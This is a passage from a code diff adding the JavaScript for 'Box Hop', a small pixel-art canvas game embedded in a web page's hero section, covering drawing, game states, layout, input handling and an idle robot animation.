+        tx(n + '/6', MW - 8, 12, 9, C.pale, 'right');
+        tx('dropped', 108, 12, 7, C.dim, 'right', 's'); for (i = 0; i < 3; i++) { g.fillStyle = i < m.miss ? C.hot : C.dim; g.fillRect(112 + i * 7, 7, 5, 5); }
+        g.fillStyle = C.dim; g.fillRect(0, FLOOR, MW, 1);
+        g.fillStyle = C.pale; g.fillRect(101, FLOOR - 6, 118, 6); g.fillStyle = C.scr; g.fillRect(102, FLOOR - 5, 116, 4);
+        g.fillStyle = C.dim; for (i = 0; i < 8; i++) g.fillRect(106 + i * 6, FLOOR - 4, 3, 2);
+        g.fillStyle = C.phos; g.fillRect(210, FLOOR - 4, 2, 2);
+        var ref = n ? m.stack[n - 1].x : MW / 2 - BW / 2;
+        g.fillStyle = C.dim; for (y = top - 34; y < top; y += 4) { g.fillRect(ref, y, 1, 2); g.fillRect(ref + BW - 1, y, 1, 2); }
+        m.stack.forEach(function (b, j) { dbox(b.x, FLOOR - 6 - (j + 1) * BH, OWNERS[j % 4], C.run); });
+        m.deb.forEach(function (d) { dbox(d.x, d.y, OWNERS[d.n % 4], C.hot); });
+        if (m.cur) dbox(m.cur.x, m.cur.y, OWNERS[n % 4], C.amber);
+        drawBot('dbot-', 44, FLOOR, false, false);
+      }
+    }
+  ];
+  function dbox(x, y, col, led) {
+    x = Math.round(x); y = Math.round(y);
+    g.fillStyle = C.pale; g.fillRect(x + 1, y, BW - 2, BH); g.fillRect(x, y + 1, BW, BH - 2);
+    g.fillStyle = C.scr; g.fillRect(x + 1, y + 1, BW - 2, BH - 2);
+    g.fillStyle = col; g.fillRect(x + 3, y + 3, 12, BH - 6);
+    g.fillStyle = C.scr; g.fillRect(x + 5, y + 5, 2, 3); g.fillRect(x + 10, y + 5, 2, 3);
+    g.fillStyle = C.dim; g.fillRect(x + 17, y + 4, 6, 1); g.fillRect(x + 17, y + 6, 4, 1);
+    g.fillStyle = led; g.fillRect(x + BW - 6, y + BH - 5, 2, 2);
+  }
+
+  /* ── update ── */
+  function update(dt) {
+    T += dt; stT += dt;
+    if (st === 'wall') upWall(dt);
+    else if (st === 'in') { if (stT > IN_DUR + .12 && (!pile || pileOn)) { st = inNext; stT = 0; } }
+    else if (st === 'title' || st === 'over' || st === 'win') { if (P.act && stT > .4) newGame(); }
+    else if (st === 'enter') { if (stT > .62) { mini = MINIS[enterM.game].init(); mini.id = enterM.game; parts = []; floats = []; st = 'intro'; stT = 0; } }
+    else if (st === 'intro') { if (stT > 3.2 || (stT > .4 && (P.act || P.left || P.right))) { st = 'mini'; stT = 0; } }
+    else if (st === 'mini') MINIS[mini.id].update(mini, dt);
+    else if (st === 'result') {
+      if (stT > 2 || (stT > .5 && P.act)) {
+        if (lives <= 0) { saveBest(); dropIn('over'); }
+        else if (wins() === 3) { score += lives * 200; hud(); saveBest(); dropIn('win'); }
+        else dropIn('wall');
+      }
+    }
+    upFx(dt);
+  }
+
+  /* ── drawing ── */
+  function step(p, n) { return Math.floor(clamp(p, 0, 1) * n) / n; }
+  function tx(s, x, y, size, col, align, font) {
+    g.font = '500 ' + size + 'px ' + (font === 'm' ? '"Geist Mono", monospace' : font === 's' ? 'Geist, system-ui, sans-serif' : '"Pixelify Sans", "Geist Mono", monospace');
+    g.fillStyle = col; g.textAlign = align || 'left'; g.textBaseline = 'alphabetic'; g.fillText(s, x, y);
+  }
+  function panel(x, y, w, h, edge, fill) {
+    g.fillStyle = edge; g.fillRect(x + 2, y, w - 4, h); g.fillRect(x, y + 2, w, h - 4);
+    g.fillStyle = fill; g.fillRect(x + 3, y + 1, w - 6, h - 2); g.fillRect(x + 1, y + 3, w - 2, h - 6);
+  }
+  // big: the space is shown small (a phone), so the card's text goes up a size
+  function card(dk, cx, cy, big, title, lines, prompt) {
+    var fs = big ? 10 : 8, lh = big ? 13 : 11;
+    var h = 32 + lines.length * lh + (prompt ? 17 : 4), w = big ? 296 : 224, x = Math.round(cx - w / 2), y = Math.round(cy - h / 2);
+    if (!dk) { g.fillStyle = 'rgba(22,24,28,.18)'; g.fillRect(x + 4, y + 4, w, h); }
+    panel(x, y, w, h, dk ? C.phos : C.ink, dk ? '#0a110e' : '#fff');
+    tx(title, cx, y + 20, 14, dk ? C.pale : C.ink, 'center');
+    lines.forEach(function (l, i) { tx(l, cx, y + 35 + i * lh, fs, dk ? C.phos : C.muted, 'center', 's'); });
+    if (prompt && Math.floor(T * 2.5) % 2 === 0) tx(prompt, cx, y + h - 9, big ? 11 : 9, dk ? C.pale : C.green, 'center');
+  }
+  function head(m, bar) {
+    g.fillStyle = C.scr; g.fillRect(0, 0, MW, MH);
+    tx(MINIS[m.id].name, 8, 13, 11, C.phos);
+    g.fillStyle = C.dim; g.fillRect(0, 18, MW, 1);
+    if (bar > 0) { g.fillStyle = bar < .25 ? C.hot : C.phos; g.fillRect(0, 18, Math.round(MW * bar), 1); }
+  }
+  function drawBot(set, x, y, moving, air) {
+    var f = air ? 'jump' : moving ? (Math.floor(T * 10) % 2 ? 'run1' : 'run2') : 'stand';
+    g.drawImage(SP[set + f], Math.round(x) - 7, Math.round(y) - 15);
+  }
+  function drawFx(w) {
+    parts.forEach(function (p) { g.fillStyle = p.c; g.fillRect(Math.round(p.x), Math.round(p.y), 2, 2); });
+    floats.forEach(function (f) { tx(f.s, clamp(f.x, 30, w - 30), Math.round(f.y - Math.floor(f.t * 10) * 1.6), 8, f.c, 'center'); });
+  }
+  // how far above its place a screen is: they fall in one after another, and fly off when you go inside one
+  function monOff(m, i) {
+    if (st === 'in') return -Math.round((1 - step((stT - i * .05) / .3, 5)) * (m.y + 52));
+    if (st === 'enter' && m !== enterM) return -Math.round(step(stT / .3, 5) * (m.y + 52));
+    return 0;
+  }
+  function drawPile() { PILE.forEach(function (b, i) { g.drawImage(SP.pile[i], pile.x + b[0], pile.y + b[1]); }); }
+  function drawWall(live) {
+    MONS.forEach(function (m, i) {
+      var off = monOff(m, i);
+      if (off <= -(m.y + 52)) return;
+      var x = m.sx, y = m.sy + off, my = m.y + off, led = C.mid;
+      g.drawImage(SP.mon, m.x - 3, my);
+      if (m.state === 'lit' && live) {
+        var blink = m.t < 1.3 && Math.floor(m.t * 8) % 2, o = Math.floor(T * 4) % 2;
+        g.fillStyle = blink ? C.off : C.lit; g.fillRect(x, y, 32, 18);
+        if (!blink) { var ic = SP.icons[m.game]; g.drawImage(ic, x + ((32 - ic.width) >> 1), y + ((18 - ic.height) >> 1)); }
+        g.fillStyle = C.run;
+        g.fillRect(m.x - 2 - o, my - 3 - o, 44 + o * 2, 1); g.fillRect(m.x - 2 - o, my + 30 + o, 44 + o * 2, 1);
+        g.fillRect(m.x - 3 - o, my - 2 - o, 1, 32 + o * 2); g.fillRect(m.x + 42 + o, my - 2 - o, 1, 32 + o * 2);
+        led = C.run;
+      } else if (m.state === 'warn' && live) {
+        g.fillStyle = Math.floor(m.t * 12) % 2 ? C.warn : C.off; g.fillRect(x, y, 32, 18);
+        g.fillStyle = C.hot; g.fillRect(x + 15, y + 4, 2, 7); g.fillRect(x + 15, y + 13, 2, 2);
+        led = C.red;
+      } else {
+        g.fillStyle = C.off; g.fillRect(x, y, 32, 18);
+        g.fillStyle = C.glare; g.fillRect(x + 2, y + 2, 3, 1); g.fillRect(x + 2, y + 3, 1, 2);
+      }
+      g.fillStyle = led; g.fillRect(m.x + 33, my + 25, 2, 1);
+    });
+    if (live) {
+      if (sw.on) g.drawImage(SP.sweep[Math.floor(T * 12) % 2], Math.round(sw.x), GROUND - 8);
+      else if (sw.warn > 0 && Math.floor(sw.warn * 8) % 2) { var ex = sw.dir > 0 ? 4 : W - 6; g.fillStyle = C.amber; g.fillRect(ex, GROUND - 14, 2, 7); g.fillRect(ex, GROUND - 5, 2, 2); }
+    }
+    if (pile && pileOn) drawPile();
+    if (live) items.forEach(function (it) { var s = SP.items[it.kind]; g.drawImage(s, Math.round(it.x - s.width / 2), Math.round(it.y - s.height / 2)); });
+  }
+  // the big screen a mini game plays on, in canvas pixels: it stands on the ground under the middle of the wall
+  function miniRect() {
+    var cw = W * k, w = MW * km, h = MH * km, f = clamp(Math.floor((cw - w) / 2), 0, 4 * k);
+    var cx = clamp(Math.round((OX + 160) * k), f + w / 2, cw - f - w / 2);
+    return { x: Math.round(cx - w / 2), y: (GROUND - 11) * k - h, w: w, h: h, f: f };
+  }
+  function drawCase(r) {
+    var f = r.f, e = Math.min(k, f), x = r.x - f, y = r.y - 4 * k, w = r.w + f * 2, h = r.h + 13 * k;
+    g.fillStyle = C.ink; g.fillRect(x + e, y, w - e * 2, h); g.fillRect(x, y + k, w, h - k * 2);
+    g.fillStyle = '#fff'; g.fillRect(x + e, y + k, w - e * 2, h - k * 2);
+    g.fillStyle = C.light; g.fillRect(x + e, y + h - 6 * k, w - e * 2, 5 * k);
+    g.fillStyle = C.mid; g.fillRect(x + e + 4 * k, y + h - 4 * k, 22 * k, k);
+    g.fillStyle = C.run; g.fillRect(x + w - e - 8 * k, y + h - 4 * k, 3 * k, k);
+    g.fillStyle = C.ink; g.fillRect(r.x - e, r.y - k, r.w + e * 2, r.h + k * 2);
+    g.fillRect(x + 8 * k, y + h, 10 * k, 2 * k); g.fillRect(x + w - 18 * k, y + h, 10 * k, 2 * k);
+  }
+  function draw() {
+    g.setTransform(1, 0, 0, 1, 0, 0); g.clearRect(0, 0, cv.width, cv.height); g.imageSmoothingEnabled = false;
+    var sh = shake > 0 ? (Math.floor(T * 40) % 2 ? 1 : -1) : 0, i, r;
+    var inMini = st === 'intro' || st === 'mini' || st === 'result';
+    g.setTransform(k, 0, 0, k, inMini ? 0 : sh * k, 0);
+    g.fillStyle = C.ink; g.fillRect(-2, GROUND, W + 4, 1);
+    g.fillStyle = C.dash; for (i = 1; i < W; i += 4) g.fillRect(i, GROUND + 2, 2, 1);
+    if (!inMini) {
+      var wbig = k / dpr < 1.6, cx = clamp(OX + 160, wbig ? 150 : 114, W - (wbig ? 150 : 114)), cy = Math.round(GROUND / 2) + 2;
+      drawWall(st !== 'in' && st !== 'title');
+      if (st !== 'enter' && (!pile || pileOn) && !(st === 'wall' && bot.inv > 0 && Math.floor(T * 14) % 2)) drawBot('bot-', bot.x, bot.y, st === 'wall' && bot.vx !== 0, !bot.on);
+      drawFx(W);
+      if (st === 'enter') {
+        var p = step((stT - .1) / .45, 6), m = enterM, a = { x: m.sx * k, y: m.sy * k, w: 32 * k, h: 18 * k };
+        r = miniRect();
+        g.setTransform(1, 0, 0, 1, 0, 0);
+        if (p === 1) drawCase(r);
+        g.fillStyle = C.scr; g.fillRect(a.x + (r.x - a.x) * p, a.y + (r.y - a.y) * p, a.w + (r.w - a.w) * p, a.h + (r.h - a.h) * p);
+      } else if (st === 'title') {
+        card(false, cx, cy, wbig, 'Box Hop', ['Jump into a lit screen to go inside.', 'Dodge what the other screens throw,', 'and the sweeper on the floor.'], TOUCH ? 'Tap to start' : 'Press space to start');
+      } else if (st === 'over') {
+        card(false, cx, cy, wbig, 'Out of checkpoints', ['Score ' + score + (best ? ', best ' + best : '')], TOUCH ? 'Tap to try again' : 'Press space to try again');
+      } else if (st === 'win') {
+        card(false, cx, cy, wbig, 'All three boxes are running', ['Score ' + score + (best ? ', best ' + best : ''), 'Now try it for real: npx agentbox claude'], TOUCH ? 'Tap to play again' : 'Press space to play again');
+      }
+    } else {
+      var M = MINIS[mini.id], mbig = km / dpr < 1.6;
+      if (pile && pileOn) drawPile();
+      r = miniRect();
+      g.setTransform(1, 0, 0, 1, 0, 0); drawCase(r);
+      g.save(); g.beginPath(); g.rect(r.x, r.y, r.w, r.h); g.clip();
+      g.setTransform(km, 0, 0, km, r.x + sh * km, r.y);
+      M.draw(mini); drawFx(MW);
+      if (st === 'intro') card(true, MW / 2, 96, mbig, M.name, [M.goal, TOUCH && M.tap ? M.tap : M.keys], stT > .4 ? (TOUCH ? 'Tap to begin' : 'Press space') : '');
+      else if (st === 'result') card(true, MW / 2, 96, mbig, result.won ? 'Done' : 'Failed', [result.msg, result.won ? '+' + result.pts + ' points' : lives > 0 ? 'That cost a checkpoint.' : 'That was the last checkpoint.'], '');
+      g.drawImage(scan, 0, 0);
+      g.restore();
+    }
+  }
+
+  /* ── the stage: the hero itself ── */
+  function hud() {
+    if (!els.lives) return;
+    var h = '';
+    for (var i = 0; i < 3; i++) h += '<i class="px' + (i < lives ? '' : ' lost') + '">' + PX.svg('floppy') + '</i>';
+    els.lives.innerHTML = h; els.lives.setAttribute('aria-label', Math.max(0, lives) + ' of 3 checkpoints left');
+    els.score.textContent = score;
+    [].forEach.call(els.goals, function (el, n) { el.classList.toggle('ok', done[n]); });
+  }
+  // Size the world from the hero. Wide: the canvas covers the hero (from under the top bar to the block
+  // below it) at 3 CSS px per pixel, the ground sits where the hero's own ground line was, the pile keeps
+  // its right edge and the status strip takes the gap under the hero. Narrow: the hero's content steps
+  // aside and the stage gets a fixed 228-pixel-high strip.
+  var lastW = 0;
+  function layout() {
+    dpr = window.devicePixelRatio || 1;
+    sec.classList.remove('gm-compact'); hero.style.minHeight = ''; els.root.classList.add('wide');   // out of the flow while measuring
+    var cs = getComputedStyle(sec), padL = parseFloat(cs.paddingLeft), padR = parseFloat(cs.paddingRight);
+    var two = getComputedStyle(hero).gridTemplateColumns.split(' ').length > 1, cssW = lastW = sec.clientWidth, px, x0;
+    k = Math.max(1, Math.floor(3 * dpr)); px = k / dpr;
+    x0 = Math.floor((cssW - padR) / px) - 44;
+    compact = !two || x0 - 8 < 270;
+    if (!compact) {
+      var top = sec.getBoundingClientRect().top, hr = hero.getBoundingClientRect(), nx = els.root.nextElementSibling;
+      var gap = Math.max(48, nx ? nx.getBoundingClientRect().top - hr.bottom : parseFloat(cs.paddingBottom));
+      var up = hr.bottom - top, need = Math.ceil(176 * px);   // room above the ground for three shelves
+      if (up < need) { hero.style.minHeight = hr.height + need - up + 'px'; up = need; }
+      W = Math.floor(cssW / px); H = Math.floor((up + gap) / px); GROUND = Math.floor(up / px) - 2;
+      pile = { x: x0, y: GROUND - 55 }; OX = Math.round((x0 - 6) / 2 - 160);
+      els.root.style.margin = ''; els.hud.style.cssText = 'left:' + padL + 'px;right:' + padR + 'px;height:' + gap + 'px';
+    } else {
+      sec.classList.add('gm-compact');
+      k = clamp(Math.floor(cssW * dpr / 300), 1, Math.max(1, Math.floor(3 * dpr))); px = k / dpr;
+      W = Math.floor(cssW / px); H = 228; GROUND = 220; pile = null; OX = Math.round(W / 2 - 160);
+      els.root.style.margin = '0 ' + -padL + 'px'; els.hud.style.cssText = 'padding:0 ' + padL + 'px';
+    }
+    els.root.classList.toggle('wide', !compact);
+    km = Math.max(1, Math.min(Math.floor((GROUND - 15) * k / MH), Math.floor(W * k / MW)));
+    cv.width = W * k; cv.height = H * k; cv.style.width = W * px + 'px'; cv.style.height = H * px + 'px';
+    place();
+  }
+  // the transform that puts the hero's pile exactly where the canvas draws it
+  function sceneTf() {
+    var a = scene.getBoundingClientRect(), c = cv.getBoundingClientRect(), px = k / dpr;
+    return 'translate(' + (c.left + pile.x * px - a.left) + 'px,' + (c.top + pile.y * px - a.top) + 'px) scale(' + px / (a.width / 44) + ')';
+  }
+  function frame(ms) {
+    if (!isOpen) return;
+    var dt = Math.min(.034, (ms - lastMs) / 1000 || 0); lastMs = ms;
+    if (seen) { update(dt); draw(); }
+    P = {};
+    requestAnimationFrame(frame);
+  }
+  function set(name, down) { if (down && !K[name]) P[name] = true; K[name] = down; }
+  function release(c) {
+    c = c.length === 1 ? c.toLowerCase() : c;
+    var name = { ArrowLeft: 'left', a: 'left', ArrowRight: 'right', d: 'right', ArrowDown: 'down', s: 'down', ArrowUp: 'act', w: 'act' }[c];
+    if (name) set(name, false);
+  }
+  // keys belong to the game only while it is on screen and focus is not on something else in the page
+  function onKey(e) {
+    if (!isOpen) return;
+    var down = e.type === 'keydown', c = e.key, onBtn = e.target && e.target.closest && e.target.closest('button');
+    if (!down) { if (c === ' ' || c === 'Enter') { if (!onBtn) set('act', false); } else release(c); return; }
+    if (!seen || e.metaKey || e.ctrlKey || e.altKey || !(e.target === document.body || els.root.contains(e.target))) return;
+    if (c === 'Escape') close();
+    else if (c === 'ArrowLeft' || c === 'a' || c === 'A') set('left', down);
+    else if (c === 'ArrowRight' || c === 'd' || c === 'D') set('right', down);
+    else if (c === 'ArrowDown' || c === 's' || c === 'S') set('down', down);
+    else if (c === 'ArrowUp' || c === 'w' || c === 'W') set('act', down);
+    else if (c === ' ' || c === 'Enter') { if (onBtn) return; set('act', down); }
+    else return;
+    e.preventDefault();
+  }
+  function build() {
+    var root = document.createElement('div'); root.className = 'gm'; root.id = 'gm'; root.hidden = true;
+    root.setAttribute('role', 'group'); root.setAttribute('aria-label', 'Box Hop, a mini game');
+    root.innerHTML = '<canvas class="gm-cv" tabindex="0" aria-label="Box Hop game. Arrow keys move, space jumps, escape leaves."></canvas>'
+      + '<div class="gm-hud"><b class="gm-name">Box Hop</b><span class="gm-goals" aria-hidden="true">' + MINIS.map(function (m) { return '<i>' + m.name + '</i>'; }).join('') + '</span>'
+      + '<span class="gm-keys"><span><kbd>←</kbd><kbd>→</kbd>Move</span><span><kbd>Space</kbd>Jump</span><span class="gm-k3"><kbd>↓</kbd>Drop down</span><span><kbd>Esc</kbd>Leave</span></span>'
+      + '<span class="gm-pad"><button type="button" data-k="left" aria-label="Left"><i class="px">' + PX.svg('gmArrow') + '</i></button>'
+      + '<button type="button" data-k="right" aria-label="Right"><i class="px flip">' + PX.svg('gmArrow') + '</i></button>'
+      + '<button type="button" data-k="act" class="gm-act">Jump</button></span>'
+      + '<span class="gm-side"><span class="gm-lives" role="img"></span><span class="gm-score" aria-label="Score">0</span>'
+      + '<button type="button" class="gm-btn gm-snd" aria-pressed="false">Sound off</button>'
+      + '<button type="button" class="gm-btn gm-x" aria-label="Leave the game"><i class="px">' + PX.svg('gmX') + '</i></button></span></div>';
+    hero.after(root);
+    els = { root: root, hud: root.querySelector('.gm-hud'), lives: root.querySelector('.gm-lives'),
+      score: root.querySelector('.gm-score'), goals: root.querySelectorAll('.gm-goals i'), snd: root.querySelector('.gm-snd') };
+    cv = root.querySelector('canvas'); g = cv.getContext('2d');
+    root.querySelector('.gm-x').addEventListener('click', close);
+    els.snd.addEventListener('click', function () {
+      snd = !snd; els.snd.textContent = snd ? 'Sound on' : 'Sound off'; els.snd.setAttribute('aria-pressed', snd); if (snd) beep('good'); cv.focus({ preventScroll: true });
+    });
+    cv.addEventListener('pointerdown', function (e) {
+      cv.focus({ preventScroll: true }); e.preventDefault();
+      if (st === 'mini' && mini && mini.id === 1) { var r = cv.getBoundingClientRect(), mr = miniRect(); P[e.clientX - r.left < (mr.x + mr.w / 2) / cv.width * r.width ? 'left' : 'right'] = true; }
+      else P.act = true;
+    });
+    [].forEach.call(root.querySelectorAll('.gm-pad button'), function (b) {
+      var name = b.dataset.k;
+      b.addEventListener('pointerdown', function (e) { e.preventDefault(); set(name, true); });
+      ['pointerup', 'pointercancel', 'pointerleave'].forEach(function (ev) { b.addEventListener(ev, function () { set(name, false); }); });
+      b.addEventListener('contextmenu', function (e) { e.preventDefault(); });
+    });
+    document.addEventListener('keydown', onKey); document.addEventListener('keyup', onKey);
+    window.addEventListener('blur', function () { K = {}; });
+    window.addEventListener('resize', function () {
+      if (!isOpen || sec.clientWidth === lastW) return;   // a phone's address bar hiding is not a resize worth a restart
+      var s = st; layout();
+      if (s !== 'intro' && s !== 'mini' && s !== 'result') { resetWall(); st = s === 'enter' ? 'wall' : s; }
+      pileOn = !compact; if (pileOn) scene.style.visibility = 'hidden';
+      draw();
+    });
+    if ('IntersectionObserver' in window) new IntersectionObserver(function (es) {
+      seen = es[0].intersectionRatio >= .5; if (!seen) K = {}; lastMs = 0;
+    }, { threshold: [.5] }).observe(cv);
+    buildSprites();
+  }
+  function stopScene() { if (sceneAnim) { sceneAnim.onfinish = null; sceneAnim.cancel(); sceneAnim = null; } }
+  function open() {
+    if (isOpen) return;
+    if (!els.root) build();
+    isOpen = true; seen = true; K = {}; P = {}; pileOn = false;
+    stopScene(); stopIdle(); scene.classList.remove('hot');
+    sec.classList.remove('gm-back'); sec.classList.add('gm-on'); if (copy) copy.inert = true;
+    els.root.hidden = false; layout();
+    score = 0; lives = 3; done = [false, false, false]; dropIn('title'); hud();
+    if (!compact) {
+      // the hero's pile shrinks into its place on the stage, then the canvas takes over drawing it
+      if (RM) { scene.style.visibility = 'hidden'; pileOn = true; }
+      else {
+        scene.style.transformOrigin = '0 0';
+        sceneAnim = scene.animate([{ transform: 'none' }, { transform: sceneTf() }], { duration: 520, easing: 'steps(6)', fill: 'forwards' });
+        sceneAnim.onfinish = function () { scene.style.visibility = 'hidden'; pileOn = true; };
+      }
+    }
+    cv.focus({ preventScroll: true }); lastMs = 0;
+    els.root.scrollIntoView({ block: 'nearest', behavior: RM ? 'auto' : 'smooth' });
+    if (document.fonts && document.fonts.load) document.fonts.load('500 10px "Pixelify Sans"');
+    requestAnimationFrame(frame);
+  }
+  function close() {
+    if (!isOpen) return;
+    isOpen = false;
+    stopScene(); scene.style.visibility = '';
+    if (!compact && !RM) {
+      sceneAnim = scene.animate([{ transform: sceneTf() }, { transform: 'none' }], { duration: 420, easing: 'steps(6)' });
+      sceneAnim.onfinish = function () { scene.style.transformOrigin = ''; sceneAnim = null; };
+    } else scene.style.transformOrigin = '';
+    els.root.hidden = true; sec.classList.remove('gm-on', 'gm-compact'); hero.style.minHeight = ''; if (copy) copy.inert = false;
+    sec.classList.add('gm-back'); setTimeout(function () { sec.classList.remove('gm-back'); }, 420);
+    btn.focus({ preventScroll: true }); hero.scrollIntoView({ block: 'nearest' });
+  }
+
+  /* ── the way in: the robot on the hero ── */
+  var btn = document.createElement('button');
+  btn.type = 'button'; btn.className = 'play-bot'; btn.setAttribute('aria-label', 'Play Box Hop, a mini game');
+  btn.innerHTML = '<span class="play-tip" aria-hidden="true">Play?</span><span class="play-say" aria-hidden="true"></span>';
+  scene.removeAttribute('aria-hidden'); scene.appendChild(btn);
+  btn.addEventListener('click', open);
+  ['mouseenter', 'focus'].forEach(function (ev) { btn.addEventListener(ev, function () { scene.classList.add('hot'); }); });
+  ['mouseleave', 'blur'].forEach(function (ev) { btn.addEventListener(ev, function () { scene.classList.remove('hot'); }); });
+  setTimeout(function () { btn.classList.add('hint'); setTimeout(function () { btn.classList.remove('hint'); }, 4200); }, 2600);
+
+  /* ── the robot asks for attention ────────────────────────────────
+     When the visitor has spent 10 seconds below the hero and comes back up, the robot hops down one side
+     of the pile and up the other, talking in a speech balloon. Positions are offsets from its place on
+     top of the pile, in the hero scene's own pixels; CSS moves the robot and its button by --bx / --by. */
+  var sayEl = btn.querySelector('.play-say'), idle = null;
+  var HOME = [0, 0], RM1 = [7, 13], RB = [14, 26], MB = [0, 26], LB = [-14, 26], LM = [-7, 13];
+  var SCRIPT = [['say', 'Psst. Up here!'], ['hop', HOME, 4], ['hop', HOME, 4], ['wait', 500],
+    ['hop', RM1], ['hop', RB], ['say', 'Need a break?'], ['wait', 700],
+    ['hop', MB], ['hop', LB], ['hop', LM], ['hop', HOME],
+    ['say', 'Click me to play'], ['hop', HOME, 4], ['wait', 6500]];
+  function pose(x, y) { scene.style.setProperty('--bx', x); scene.style.setProperty('--by', y); }
+  function stopIdle() {
+    if (idle) { clearTimeout(idle.timer); cancelAnimationFrame(idle.raf); }
+    idle = null; pose(0, 0); btn.classList.remove('say');
+  }
+  function runIdle() {
+    if (idle || isOpen) return;
+    var tok = idle = { i: 0, pos: HOME, timer: 0, raf: 0 };
+    sayEl.textContent = ''; btn.classList.add('say');
+    if (RM) { sayEl.textContent = 'Click me to play'; tok.timer = setTimeout(stopIdle, 7000); return; }
+    function type(text) {
+      var n = 0;
+      (function tick() {
+        if (idle !== tok) return;
+        sayEl.textContent = text.slice(0, ++n);
+        tok.timer = setTimeout(n < text.length ? tick : next, n < text.length ? 36 : 380);
+      })();
+    }
+    function hop(to, h) {
+      var from = tok.pos, t0 = performance.now();
+      (function fr(now) {
+        if (idle !== tok) return;
+        var p = Math.round(clamp((now - t0) / 380, 0, 1) * 7) / 7;   // seven frames a hop, on the pixel grid
+        pose(Math.round(from[0] + (to[0] - from[0]) * p), Math.round(from[1] + (to[1] - from[1]) * p - h * 4 * p * (1 - p)));
+        if (p < 1) tok.raf = requestAnimationFrame(fr); else { tok.pos = to; tok.timer = setTimeout(next, 150); }
+      })(t0);
+    }
+    function next() {
+      if (idle !== tok) return;
+      var s = SCRIPT[tok.i++];
+      if (!s) stopIdle();
+      else if (s[0] === 'say') type(s[1]);
+      else if (s[0] === 'wait') tok.timer = setTimeout(next, s[1]);
+      else hop(s[1], s[2] || 6);
+    }
+    next();
+  }
+  if ('IntersectionObserver' in window) {
+    var away = 0, armed = false, vis = 1;
+    new IntersectionObserver(function (es) {
+      vis = es[0].intersectionRatio;
+      if (vis >= .6 && armed && !isOpen && !idle) { armed = false; away = 0; setTimeout(runIdle, 600); }
+    }, { threshold: [0, .6] }).observe(scene);
+    setInterval(function () {   // count the seconds spent with the hero scrolled away above
+      if (document.hidden || isOpen || armed || vis > 0 || scene.getBoundingClientRect().bottom >= 0) return;
+      if (++away >= 10) armed = true;
+    }, 1000);
+  }
+
+  // For reviewing: BoxHop.play(n) opens straight into mini game n (0 Teleport, 1 Approvals, 2 Boxes), BoxHop.wave() plays the robot's hop-and-talk
+  window.BoxHop = { open: open, close: close, wave: runIdle, play: function (n) { open(); stopScene(); if (!compact) { scene.style.visibility = 'hidden'; pileOn = true; } newGame(); mini = MINIS[n].init(); mini.id = n; st = 'intro'; stT = 0; } };
 })();
 </script>
 <script>
